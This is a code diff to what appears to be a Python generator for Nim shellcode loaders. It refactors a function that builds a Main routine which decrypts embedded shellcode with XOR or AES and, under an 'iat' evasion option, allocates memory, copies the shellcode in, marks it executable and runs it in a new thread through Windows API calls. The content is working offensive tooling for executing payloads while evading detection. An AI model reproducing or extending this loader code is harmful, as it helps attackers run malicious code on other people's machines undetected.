@@ -11,13 +11,11 @@ import winim/core
 import nimcrypto/[aes, gcm]
     """
 
-def generate_main_function(evasion_options,encryption_options):
-
-    with open(payload_path, 'r', encoding='utf-8') as f:
-        shellcode_declaration = f.read().strip()
-    f.close()
+def generate_main_function(evasion_options,encryption_options,shellcode_declaration):
 
     main=["proc Main() ="]
+    
+    main.extend(shellcode_declaration)
     if encryption_options["xor"]:
         main.extend(["  let shellcode_decrypted = xor_tab(shellcode)"]),
     elif encryption_options["aes"]:
@@ -38,12 +36,12 @@ def generate_main_function(evasion_options,encryption_options):
         ])
     if evasion_options["iat"]:
         main.extend([
-            f"  let allocated = iat_VirtualAlloc(nil, {shellcode_var}.len, MEM_COMMIT, PAGE_READWRITE)",
+            f"  let allocated = iat_VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)",
             "",
-            f"  copyMem(allocated, unsafeAddr {shellcode_var}[0], {shellcode_var}.len)",
+            f"  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)",
             "",
             "  var oldProtect: DWORD",
-            f"  discard iat_VirtualProtect(allocated, cast[SIZE_T]({shellcode_var}.len), PAGE_EXECUTE_READ, addr oldProtect)",
+            f"  discard iat_VirtualProtect(allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)",
             "",
             "  var threadId: DWORD",
             "  let thread = iat_CreateThread(",
